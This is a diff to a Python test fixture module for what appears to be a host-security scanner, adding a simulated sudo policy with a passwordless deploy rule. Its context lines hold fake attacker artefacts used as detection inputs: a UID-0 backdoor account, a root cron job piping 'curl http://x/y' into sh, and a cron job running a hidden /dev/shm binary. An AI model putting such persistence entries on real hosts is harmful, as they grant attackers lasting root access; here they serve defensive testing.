@@ -4,6 +4,7 @@ seconds; attacker-style changes become IR leads (src/posture/scanners/triage.py,
 from __future__ import annotations
 
 import base64
+import json
 import sys
 from pathlib import Path
 
@@ -19,6 +20,20 @@ KEY = base64.b64encode(b"\x00\x00\x00\x0bssh-ed25519" + bytes(36)).decode()
 PASSWD = ("root:x:0:0:root:/root:/bin/bash\nscan:x:1000:1000::/home/scan:/bin/sh\n"
           "toor:x:0:0:backdoor:/var/tmp/.t:/bin/bash\n")  # fmt: skip
 GROUP = "sudo:x:27:scan,alice\ndocker:x:998:bob\nusers:x:100:scan\n"
+
+
+def _spec(users: list[dict], nopasswd: bool = False) -> dict:
+    options = [{"authenticate": False}] if nopasswd else []
+    return {
+        "User_List": users,
+        "Host_List": [{"hostname": "ALL"}],
+        "Cmnd_Specs": [{"runasusers": [{"username": "ALL"}], "Options": options, "Commands": [{"command": "ALL"}]}],
+    }
+
+
+# what `cvtsudoers -f json -e` prints for the sudo files above (sudo's own reading)
+POLICY = json.dumps({"User_Specs": [_spec([{"username": "root"}]), _spec([{"usergroup": "sudo"}]),
+                                    _spec([{"username": "deploy"}], nopasswd=True)]})  # fmt: skip
 
 
 def _files(*entries: tuple[str, str]) -> str:
@@ -37,6 +52,7 @@ def _outputs(**over) -> dict:
                                            ("/home/scan/.ssh/authorized_keys", f'from="192.0.2.1" ssh-ed25519 {KEY} scan\n'))},
         "sudo": {"rc": 0, "stdout": _files(("/etc/sudoers.d/deploy", "deploy ALL=(ALL) \\\n  NOPASSWD: ALL\n"),
                                            ("/etc/sudoers", "root ALL=(ALL:ALL) ALL\n%sudo ALL=(ALL:ALL) ALL\n"))},
+        "sudo_policy": {"rc": 0, "stdout": POLICY},
         "cron": {"rc": 0, "stdout": _files(("/etc/cron.d/updater", "* * * * * root curl -fsSL http://x/y | sh\n"),
                                            ("/etc/cron.d/cache", "SHELL=/bin/sh\n*/5 * * * * root /dev/shm/.k/run\n"),
                                            ("/etc/crontab", "17 * * * * root cd / && run-parts --report /etc/cron.hourly\n"))},
